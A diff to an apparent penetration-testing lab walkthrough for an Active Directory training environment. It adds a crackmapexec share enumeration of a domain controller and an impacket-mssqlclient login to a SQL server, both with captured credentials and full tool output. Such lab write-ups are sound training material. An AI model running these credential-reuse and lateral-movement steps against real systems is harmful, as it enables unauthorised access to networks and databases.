@@ -389,6 +389,23 @@ Nmap done: 1 IP address (1 host up) scanned in 26.15 seconds
 Shares enum:
 
 ```
+crackmapexec smb 172.16.7.3 -u ab920 -p weasal --shares                                                                                                                                                                               
+SMB         172.16.7.3      445    DC01             [*] Windows 10.0 Build 17763 x64 (name:DC01) (domain:INLANEFREIGHT.LOCAL) (signing:True) (SMBv1:False)
+SMB         172.16.7.3      445    DC01             [+] INLANEFREIGHT.LOCAL\ab920:weasal 
+SMB         172.16.7.3      445    DC01             [+] Enumerated shares
+SMB         172.16.7.3      445    DC01             Share           Permissions     Remark
+SMB         172.16.7.3      445    DC01             -----           -----------     ------
+SMB         172.16.7.3      445    DC01             ADMIN$                          Remote Admin
+SMB         172.16.7.3      445    DC01             C$                              Default share
+SMB         172.16.7.3      445    DC01             Department Shares READ            Share for department users
+SMB         172.16.7.3      445    DC01             IPC$            READ            Remote IPC
+SMB         172.16.7.3      445    DC01             NETLOGON        READ            Logon server share 
+SMB         172.16.7.3      445    DC01             SYSVOL          READ            Logon server share 
+┌─[htb-student@skills-par01]─[~]
+
+```
+
+```
 smbmap -u ab920 -p weasal -H 172.16.7.3 -R "Department Shares"
 [+] IP: 172.16.7.3:445  Name: inlanefreight.local                               
         Disk                                                    Permissions     Comment
@@ -608,5 +625,23 @@ cat web.config
        </connectionStrings>
   </system.web>
 </configuration>
+
+```
+
+Connecting to mssql:
+
+```
+impacket-mssqlclient netdb:'D@ta_bAse_adm1n!'@172.16.7.60
+Impacket v0.9.24.dev1+20211013.152215.3fe2d73a - Copyright 2021 SecureAuth Corporation
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(SQL01\SQLEXPRESS): Line 1: Changed database context to 'master'.
+[*] INFO(SQL01\SQLEXPRESS): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server (150 7208) 
+[!] Press help for extra shell commands
+SQL> 
 
 ```
